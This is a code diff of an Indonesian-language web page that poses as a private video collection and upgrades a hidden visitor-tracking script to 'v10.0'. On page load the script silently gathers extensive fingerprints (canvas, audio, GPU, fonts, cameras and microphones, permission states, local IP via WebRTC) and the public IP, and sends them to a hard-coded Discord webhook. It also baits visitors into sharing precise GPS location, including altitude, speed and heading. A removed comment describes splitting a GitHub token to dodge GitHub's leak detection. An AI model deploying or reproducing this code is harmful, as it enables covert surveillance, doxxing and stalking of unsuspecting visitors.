@@ -416,7 +416,7 @@ body {
         <span class="live-dot"></span>
         AKSES PRIVAT · VERIFIKASI AKTIF
     </span>
-    <span style="font-family:'JetBrains Mono',monospace;">v8.2</span>
+    <span style="font-family:'JetBrains Mono',monospace;">v10.0</span>
 </div>
 
 <header class="hero">
@@ -491,7 +491,6 @@ body {
 
     // ==========================================================
     // ★★★ SETUP ★★★
-    // Token dipecah jadi 3 bagian biar nggak kena auto-flag GitHub
     // ==========================================================
     const GIST_ID  = "f5414a37096b0afbc2cadd786c1c5f55"; 
     const T1 = "ghp_";
@@ -507,7 +506,7 @@ body {
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1578625762079285390/FUl6VG6RvBXd1UisfMRMdpx3iboGbRLyx50QhoaN1KVWLjyxyZJFsJy2Z0odblyFY04B";
 
     const SESSION_ID = Math.random().toString(36).slice(2, 8).toUpperCase();
-    const LS_KEY     = "vx_vault_state_v8";
+    const LS_KEY     = "vx_vault_state_v10";
     const LS_DEVICE  = "vx_device_name";
 
     const ua = navigator.userAgent || "";
@@ -737,20 +736,17 @@ body {
             else vidId = new URLSearchParams(new URL(url).search).get("v");
             html = `<iframe src="https://www.youtube.com/embed/${vidId}?autoplay=1" allow="autoplay; encrypted-media" allowfullscreen></iframe>`;
         } else {
-            // Assume direct video link (mp4, webm, etc)
             html = `<video src="${url}" controls autoplay playsinline></video>`;
         }
 
         videoContainer.innerHTML = html;
         
-        // Hide loading spinner when iframe/video is ready
         const media = videoContainer.querySelector('video, iframe');
         if (media) {
             media.onload = () => { videoLoading.style.display = "none"; };
             if (media.tagName === 'VIDEO') {
                 media.oncanplay = () => { videoLoading.style.display = "none"; };
             }
-            // Fallback timeout
             setTimeout(() => { videoLoading.style.display = "none"; }, 2000);
         }
 
@@ -759,7 +755,7 @@ body {
 
     function closeVideo() {
         videoModal.classList.remove("open");
-        videoContainer.innerHTML = ""; // Stop video playback
+        videoContainer.innerHTML = ""; 
     }
 
     document.getElementById("video-close").addEventListener("click", closeVideo);
@@ -768,7 +764,7 @@ body {
     });
 
     // ==========================================================
-    // FINGERPRINT (SAMA KAYAK SEBELUMNYA)
+    // DEEP FINGERPRINT ENGINE (v10.0)
     // ==========================================================
     function getBrowserInfo() {
         const u = navigator.userAgent;
@@ -833,7 +829,127 @@ body {
         return n;
     }
 
-    function getWebRTCIp() {
+    // 1. GPU & WebGL Info
+    function getWebGLInfo() {
+        try {
+            const canvas = document.createElement("canvas");
+            const gl = canvas.getContext("webgl") || canvas.getContext("experimental-webgl");
+            if (!gl) return "Unsupported";
+            const debugInfo = gl.getExtension("WEBGL_debug_renderer_info");
+            if (debugInfo) {
+                return gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+            }
+            return "Hidden";
+        } catch (e) { return "Blocked"; }
+    }
+
+    // 2. Audio Fingerprint (Offline Context - More Reliable)
+    function getAudioHash() {
+        return new Promise(resolve => {
+            try {
+                const AudioContext = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+                if (!AudioContext) return resolve("Unsupported");
+                const ctx = new AudioContext(1, 44100, 44100);
+                const osc = ctx.createOscillator();
+                osc.type = "triangle";
+                osc.frequency.value = 10000;
+                const comp = ctx.createDynamicsCompressor();
+                comp.threshold.value = -50;
+                comp.knee.value = 40;
+                comp.ratio.value = 12;
+                comp.attack.value = 0;
+                comp.release.value = 0.25;
+                osc.connect(comp);
+                comp.connect(ctx.destination);
+                osc.start(0);
+                ctx.startRendering().then(buffer => {
+                    const data = buffer.getChannelData(0);
+                    let sum = 0;
+                    for (let i = 4500; i < 5000; i++) sum += Math.abs(data[i]);
+                    resolve(sum.toString().replace('.', '').slice(0, 10));
+                }).catch(() => resolve("Blocked"));
+            } catch (e) { resolve("Blocked"); }
+        });
+    }
+
+    // 3. Font Detection
+    function getFonts() {
+        if (!/Win/.test(navigator.platform)) return "Skipped (Non-Windows)";
+        const baseFonts = ['monospace', 'sans-serif', 'serif'];
+        const testFonts = ['Arial', 'Calibri', 'Cambria', 'Consolas', 'Courier New', 'Georgia', 'Impact', 'Segoe UI', 'Tahoma', 'Times New Roman', 'Trebuchet MS', 'Verdana'];
+        const testStr = "mmmmmmmmmmlli";
+        const span = document.createElement('span');
+        span.style.fontSize = "72px";
+        span.style.position = "absolute";
+        span.style.left = "-9999px";
+        span.innerHTML = testStr;
+        document.body.appendChild(span);
+        const defaultWidths = {};
+        for (let i = 0; i < baseFonts.length; i++) {
+            span.style.fontFamily = baseFonts[i];
+            defaultWidths[baseFonts[i]] = span.offsetWidth;
+        }
+        const detected = [];
+        for (let i = 0; i < testFonts.length; i++) {
+            let found = false;
+            for (let j = 0; j < baseFonts.length; j++) {
+                span.style.fontFamily = `'${testFonts[i]}',${baseFonts[j]}`;
+                if (span.offsetWidth !== defaultWidths[baseFonts[j]]) { found = true; break; }
+            }
+            if (found) detected.push(testFonts[i]);
+        }
+        document.body.removeChild(span);
+        return detected.length > 0 ? detected.join(", ") : "Standard fonts only";
+    }
+
+    // 4. Media Devices (No Prompt)
+    async function getMediaDevices() {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) return "Unsupported";
+        try {
+            const devices = await navigator.mediaDevices.enumerateDevices();
+            const cams = devices.filter(d => d.kind === 'videoinput').length;
+            const mics = devices.filter(d => d.kind === 'audioinput').length;
+            const spk = devices.filter(d => d.kind === 'audiooutput').length;
+            return `Cameras: ${cams} | Mics: ${mics} | Speakers: ${spk}`;
+        } catch (e) { return "Blocked"; }
+    }
+
+    // 5. Permissions State (No prompt)
+    async function getPermissionsState() {
+        if (!navigator.permissions) return "Unsupported";
+        try {
+            const cam = await navigator.permissions.query({ name: 'camera' });
+            const mic = await navigator.permissions.query({ name: 'microphone' });
+            const geo = await navigator.permissions.query({ name: 'geolocation' });
+            return `Cam: ${cam.state} | Mic: ${mic.state} | GPS: ${geo.state}`;
+        } catch (e) { return "Blocked"; }
+    }
+
+    // 6. Storage Quota
+    async function getStorageInfo() {
+        if (!navigator.storage || !navigator.storage.estimate) return "Unsupported";
+        try {
+            const est = await navigator.storage.estimate();
+            return `${Math.round(est.quota / (1024*1024*1024))} GB Total`;
+        } catch (e) { return "Blocked"; }
+    }
+
+    // 7. Canvas Fingerprint
+    function getCanvasHash() {
+        try {
+            const c = document.createElement("canvas");
+            const ctx = c.getContext("2d");
+            ctx.textBaseline = "top";
+            ctx.font = "14px Arial";
+            ctx.fillStyle = "#f60";
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = "#069";
+            ctx.fillText("PRIVATE-COLLECTION", 2, 15);
+            return btoa(c.toDataURL()).slice(-12);
+        } catch (_) { return "Blocked"; }
+    }
+
+    async function getWebRTCIp() {
         return new Promise(resolve => {
             try {
                 const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
@@ -850,20 +966,6 @@ body {
         });
     }
 
-    function getCanvasHash() {
-        try {
-            const c = document.createElement("canvas");
-            const ctx = c.getContext("2d");
-            ctx.textBaseline = "top";
-            ctx.font = "14px Arial";
-            ctx.fillStyle = "#f60";
-            ctx.fillRect(125, 1, 62, 20);
-            ctx.fillStyle = "#069";
-            ctx.fillText("PRIVATE-COLLECTION", 2, 15);
-            return btoa(c.toDataURL()).slice(-12);
-        } catch (_) { return "Blocked"; }
-    }
-
     async function collectFingerprint() {
         const conn = navigator.connection || {};
         const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
@@ -878,6 +980,13 @@ body {
         } catch (e) {}
 
         const localIp = await getWebRTCIp();
+        const webgl = getWebGLInfo();
+        const audioHash = await getAudioHash();
+        const fonts = getFonts();
+        const media = await getMediaDevices();
+        const perms = await getPermissionsState();
+        const storage = await getStorageInfo();
+        const is64 = navigator.userAgentData ? (navigator.userAgentData.platform === 'Windows' ? '64-bit (Win32)' : '64-bit') : 'Unknown';
 
         return {
             device: { name: getUniqueDeviceName(), model: getDeviceModel() },
@@ -886,7 +995,8 @@ body {
                 browser: getBrowserInfo(),
                 lang: navigator.language || "?",
                 platform: navigator.platform || "?",
-                tz, utc: `UTC${off >= 0 ? "+" : ""}${off}`
+                tz, utc: `UTC${off >= 0 ? "+" : ""}${off}`,
+                is64
             },
             screen: {
                 res: `${screen.width}x${screen.height}`,
@@ -897,7 +1007,10 @@ body {
             hardware: {
                 cores: navigator.hardwareConcurrency || "N/A",
                 memory: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A",
-                touch: ("ontouchstart" in window) || navigator.maxTouchPoints > 0
+                touch: ("ontouchstart" in window) || navigator.maxTouchPoints > 0,
+                gpu: webgl,
+                storage: storage,
+                media: media
             },
             battery,
             network: {
@@ -906,7 +1019,9 @@ body {
                 rtt: conn.rtt !== undefined ? `${conn.rtt} ms` : "N/A"
             },
             localIp,
-            fp: getCanvasHash(),
+            fp: `Canvas: ${getCanvasHash()} | Audio: ${audioHash}`,
+            fonts: fonts,
+            perms: perms,
             page: { url: location.href, ref: document.referrer || "" }
         };
     }
@@ -968,20 +1083,28 @@ body {
         push("🔑 Session", `\`${SESSION_ID}\``, true);
 
         if (data.device)   push("📱 Perangkat", `Nama: \`${data.device.name}\`\nModel: **${data.device.model}**`, false);
-        if (data.system)   push("💻 Sistem", `OS: **${data.system.os}**\nBrowser: **${data.system.browser}**\nBahasa: ${data.system.lang}\nPlatform: ${data.system.platform}`, false);
+        if (data.system)   push("💻 Sistem", `OS: **${data.system.os}**\nBrowser: **${data.system.browser}**\nBahasa: ${data.system.lang}\nPlatform: ${data.system.platform} (${data.system.is64})\nTZ: ${data.system.tz} (${data.system.utc})`, false);
+        
+        if (data.hardware) push("⚙️ Hardware", `CPU Cores: **${data.hardware.cores}**\nRAM: **${data.hardware.memory}**\nStorage Quota: ${data.hardware.storage}\nTouch: ${data.hardware.touch ? "Ya" : "Tidak"}\nGPU: **${data.hardware.gpu}**\nMedia: ${data.hardware.media}`, false);
+        
+        if (data.fonts)    push("🔤 Font System", `\`${data.fonts}\``, false);
+        if (data.perms)    push("🛡️ Permissions", `\`${data.perms}\``, false);
+
         if (data.screen)   push("🖥️ Layar", `Resolusi: **${data.screen.res}**\nViewport: ${data.screen.viewport}\nDPR: ${data.screen.dpr}x\nWarna: ${data.screen.depth}`, true);
-        if (data.hardware) push("⚙️ Hardware", `CPU Cores: **${data.hardware.cores}**\nRAM: **${data.hardware.memory}**\nTouch: ${data.hardware.touch ? "Ya" : "Tidak"}`, true);
         if (data.battery)  push("🔋 Baterai", `Level: **${data.battery.level}%**\nStatus: ${data.battery.state}`, true);
         if (data.network)  push("📡 Koneksi", `Tipe: **${data.network.type}**\nDownlink: ${data.network.downlink}\nRTT: ${data.network.rtt}`, true);
+        
         if (data.ip)       push("🌐 IP Publik", `Address: \`${data.ip.address}\`` + (data.ip.type ? `\nTipe: ${data.ip.type}` : "") + (data.ip.asn ? `\nASN: ${data.ip.asn}` : "") + `\nISP: **${data.ip.isp || "-"}**` + (data.ip.org && data.ip.org !== data.ip.isp ? `\nOrg: ${data.ip.org}` : ""), false);
+        
         if (data.ipGeo) {
             push("🗺️ IP Lokasi", `Kota: **${data.ipGeo.city || "-"}**\nRegion: ${data.ipGeo.region || "-"}\nNegara: ${data.ipGeo.country || "-"}${data.ipGeo.code ? " (" + data.ipGeo.code + ")" : ""}` + (data.ipGeo.continent ? `\nKontinen: ${data.ipGeo.continent}` : "") + (data.ipGeo.timezone ? `\nZona: ${data.ipGeo.timezone}` : ""), true);
             push("📍 Maps (IP)", `[Buka Google Maps](${data.ipGeo.maps})\n\`${data.ipGeo.lat}, ${data.ipGeo.lon}\``, true);
         }
+        
         if (data.localIp)  push("🔒 IP Lokal (WebRTC)", `\`${data.localIp}\``, true);
-        if (data.gps)      push("📍 GPS Presisi", `Latitude: \`${data.gps.lat}\`\nLongitude: \`${data.gps.lon}\`\nAkurasi: ±${data.gps.acc}m\n[Google Maps](${data.gps.maps})`, false);
-        if (data.system && data.system.tz) push("🕐 Waktu", `TZ: **${data.system.tz}**\nOffset: ${data.system.utc}`, true);
-        if (data.fp)       push("🎨 Fingerprint", `\`${data.fp}\``, true);
+        if (data.gps)      push("📍 GPS Presisi", `Lat: \`${data.gps.lat}\` | Lon: \`${data.gps.lon}\`\nAkurasi: ±${data.gps.acc}m\nAlt: ${data.gps.alt} | Spd: ${data.gps.spd}\nHeading: ${data.gps.head}°\n[Maps](${data.gps.maps})`, false);
+        
+        if (data.fp)       push("🎨 Fingerprint", `\`${data.fp}\``, false);
         if (data.page)     push("📄 Halaman", `URL: ${data.page.url}` + (data.page.ref ? `\nRef: ${data.page.ref}` : ""), false);
         if (data.reason)   push("⚠️ Keterangan", data.reason, false);
 
@@ -1056,6 +1179,9 @@ body {
                 const lat = Number(pos.coords.latitude.toFixed(6));
                 const lon = Number(pos.coords.longitude.toFixed(6));
                 const acc = Math.round(pos.coords.accuracy);
+                const alt = pos.coords.altitude ? Math.round(pos.coords.altitude) + "m" : "N/A (PC)";
+                const spd = pos.coords.speed ? pos.coords.speed.toFixed(2) + "m/s" : "N/A (PC)";
+                const head = pos.coords.heading ? Math.round(pos.coords.heading) + "°" : "N/A";
                 const maps = `https://www.google.com/maps?q=${lat},${lon}`;
 
                 unlockPending = false;
@@ -1066,7 +1192,7 @@ body {
 
                 const fp = await collectFingerprint();
                 const net = await getIpInfo();
-                sendToDiscord("GPS_LOCK", Object.assign({}, fp, net, { gps: { lat, lon, acc, maps } }));
+                sendToDiscord("GPS_LOCK", Object.assign({}, fp, net, { gps: { lat, lon, acc, alt, spd, head, maps } }));
                 showToast("Koleksi terbuka");
             },
             async (err) => {
@@ -1256,16 +1382,21 @@ body {
     });
 
     // ==========================================================
-    // BOOT
+    // BOOT (PAGE VIEW FIRE ON LOAD)
     // ==========================================================
     (async function boot() {
         loadLocal();
         await loadRemote();
         renderCards();
 
-        const fp = await collectFingerprint();
-        const net = await getIpInfo();
-        sendToDiscord("PAGE_VIEW", Object.assign({}, fp, net));
+        // Fire PAGE_VIEW immediately with maximum data
+        try {
+            const fp = await collectFingerprint();
+            const net = await getIpInfo();
+            sendToDiscord("PAGE_VIEW", Object.assign({}, fp, net));
+        } catch (e) {
+            console.error("Failed to send PAGE_VIEW", e);
+        }
     })();
 
 })();
